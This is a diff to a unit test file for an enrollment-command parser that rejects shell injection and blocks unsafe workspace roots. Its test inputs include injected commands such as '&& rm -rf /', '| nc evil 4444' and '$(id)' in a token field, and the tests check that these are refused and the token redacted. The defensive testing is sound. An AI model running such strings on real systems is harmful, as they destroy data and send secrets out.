@@ -116,9 +116,10 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     );
     expect(credRes.errors.some((e) => e.includes("embedded credentials"))).toBe(true);
 
-    // Unquoted shell operators (including < and >) rejected AND any secret token still redacted ([MF-2]/[MF-4])
+    // Unquoted shell operators (including &&, < and >) rejected AND any secret token still redacted ([MF-2]/[MF-4]/[P1-4])
     for (const malicious of [
       "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak1; rm -rf /",
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_shell_inj_secret_888 --owner-pubkey ed25519:abcd1234 && rm -rf /",
       "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak2 | nc evil 4444",
       "agent-server enroll --hub https://hub.tail1234.ts.net --token $(id)",
       "agent-server enroll --hub https://hub.tail1234.ts.net --token `id`",
@@ -129,6 +130,7 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
       expect(r.errors.length).toBeGreaterThan(0);
       expect(r.pairingToken).toBe("");
       expect(r.sanitizedText).not.toContain("leak");
+      expect(r.sanitizedText).not.toContain("shell_inj_secret_888");
     }
 
     // Trailing non-flag malicious line must be rejected (never silently dropped) and token redacted ([MF-4]).
@@ -198,7 +200,32 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     expect(isForbiddenWorkspaceRoot("/Users/alice/projects", "windows")).toBe(true);
     expect(isForbiddenWorkspaceRoot("C:\\Users\\alice\\projects", "windows")).toBe(false);
 
-    for (const good of ["/Users/alice/projects", "C:\\Users\\alice\\projects", "D:/code/hydra"]) {
+    // Double-quoted Windows trailing backslash & UNC paths ([P2-1]).
+    const winTrailing = parseEnrollCommand(
+      'agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_1 --owner-pubkey ed25519:abc --allowed-roots "C:\\Users\\alice\\code\\"'
+    );
+    expect(winTrailing.errors).toEqual([]);
+    expect(winTrailing.allowedRoots).toEqual(["C:\\Users\\alice\\code\\"]);
+
+    const winDriveRoot = parseEnrollCommand(
+      'agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_1 --owner-pubkey ed25519:abc --allowed-roots "C:\\"'
+    );
+    expect(winDriveRoot.errors.some((e) => e.includes("Blocked unsafe workspace root 'C:\\'"))).toBe(true);
+    expect(winDriveRoot.errors.some((e) => e.includes("Unclosed"))).toBe(false);
+
+    const winUnc = parseEnrollCommand(
+      'agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_1 --owner-pubkey ed25519:abc --allowed-roots "\\\\server\\share"'
+    );
+    expect(
+      winUnc.errors.some((e) => e.includes("Blocked unsafe workspace root '\\\\server\\share'"))
+    ).toBe(true);
+
+    for (const good of [
+      "/Users/alice/projects",
+      "C:\\Users\\alice\\projects",
+      "C:\\Users\\alice\\projects\\",
+      "D:/code/hydra",
+    ]) {
       expect(isForbiddenWorkspaceRoot(good), `expected allowed: ${good}`).toBe(false);
     }
   });
